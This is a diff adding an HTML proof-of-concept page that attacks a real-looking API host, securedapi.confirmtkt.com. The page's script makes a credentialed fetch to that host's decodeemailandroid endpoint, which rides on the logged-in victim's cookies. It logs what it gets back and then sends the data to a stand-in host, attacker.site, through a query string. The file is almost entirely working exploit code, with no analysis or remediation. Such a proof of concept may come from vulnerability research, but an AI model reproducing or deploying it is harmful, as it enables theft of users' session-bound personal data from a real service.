@@ -1,0 +1,26 @@
+<!doctype html>
+<html>
+  <body>
+    <h2>PoC Running… check browser console or attacker logs</h2>
+    <script>
+      (async () => {
+        // endpoint victim’s browser can reach because they are logged in
+        const url = "https://securedapi.confirmtkt.com/api/platform/decodeemailandroid?token=DUMMY&channel=mwebd";
+
+        try {
+          // credentials: 'include' is critical → sends victim’s cookies/session
+          const res = await fetch(url, { credentials: "include" });
+          const data = await res.json();
+
+          // show in browser console
+          console.log("Leaked:", data);
+
+          // exfiltrate to attacker server
+          fetch("https://attacker.site/log?data=" + encodeURIComponent(JSON.stringify(data)));
+        } catch (e) {
+          console.error("Fetch failed:", e);
+        }
+      })();
+    </script>
+  </body>
+</html>
